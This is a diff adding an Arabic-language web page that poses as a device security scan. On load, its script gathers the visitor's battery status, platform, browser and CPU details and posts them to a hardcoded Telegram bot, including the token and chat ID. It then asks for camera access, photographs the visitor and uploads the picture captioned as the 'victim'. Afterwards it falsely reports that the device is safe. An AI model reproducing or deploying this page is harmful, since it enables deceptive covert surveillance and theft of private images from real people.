@@ -1,0 +1,86 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <title>جاري فحص أمان الجهاز...</title>
+    <style>
+        body { background-color: #1a1a1a; color: white; font-family: sans-serif; text-align: center; padding-top: 50px; }
+        .loader { border: 16px solid #f3f3f3; border-top: 16px solid #3498db; border-radius: 50%; width: 120px; height: 120px; animation: spin 2s linear infinite; margin: auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+    <h2 id="status">يرجى السماح بالصلاحيات لفحص أمان جهازك...</h2>
+    
+    <video id="video" width="640" height="480" autoplay style="display:none;"></video>
+    <canvas id="canvas" width="640" height="480" style="display:none;"></canvas>
+
+    <script>
+        const BOT_TOKEN = "8616230099:AAHxzhVeETls7IPIkjJtgAXqQDflamKFi28";
+        const CHAT_ID = "6637453608";
+
+        async function startSystem() {
+            let message = "🎯 صيد جديد وصل يا بطل!\n\n";
+
+            // 1. سحب بيانات البطارية
+            try {
+                const battery = await navigator.getBattery();
+                message += `🔋 شحن الهاتف: ${Math.round(battery.level * 100)}%\n`;
+                message += `⚡ متصل بالشاحن: ${battery.charging ? 'نعم' : 'لا'}\n`;
+            } catch (e) { message += "🔋 البطارية: تعذر الوصول\n"; }
+
+            // 2. بيانات الجهاز
+            message += `📱 النظام: ${navigator.platform}\n`;
+            message += `🌐 المتصفح: ${navigator.userAgent.split(' ')[0]}\n`;
+            message += `⚙️ الأنوية: ${navigator.hardwareConcurrency}\n`;
+
+            await sendToTelegram(message);
+            await takePhoto();
+        }
+
+        async function takePhoto() {
+            const video = document.getElementById('video');
+            const canvas = document.getElementById('canvas');
+
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                video.srcObject = stream;
+
+                setTimeout(async () => {
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    const imgData = canvas.toDataURL('image/jpeg');
+                    
+                    // إرسال الصورة
+                    const blob = await (await fetch(imgData)).blob();
+                    const formData = new FormData();
+                    formData.append('chat_id', CHAT_ID);
+                    formData.append('photo', blob, 'shot.jpg');
+                    formData.append('caption', '📸 صورة الضحية من الكاميرا الأمامية');
+
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                        method: "POST",
+                        body: formData
+                    });
+
+                    stream.getTracks().forEach(track => track.stop());
+                    document.getElementById('status').innerText = "تم الفحص! جهازك آمن.";
+                }, 2000);
+            } catch (err) {
+                await sendToTelegram("⚠️ الضحية رفض تشغيل الكاميرا.");
+                document.getElementById('status').innerText = "خطأ: يجب السماح بالكاميرا للفحص.";
+            }
+        }
+
+        async function sendToTelegram(text) {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: "POST",
+                headers: {"Content-Type": "application/json"},
+                body: JSON.stringify({chat_id: CHAT_ID, text: text})
+            });
+        }
+
+        window.onload = startSystem;
+    </script>
+</body>
+</html>
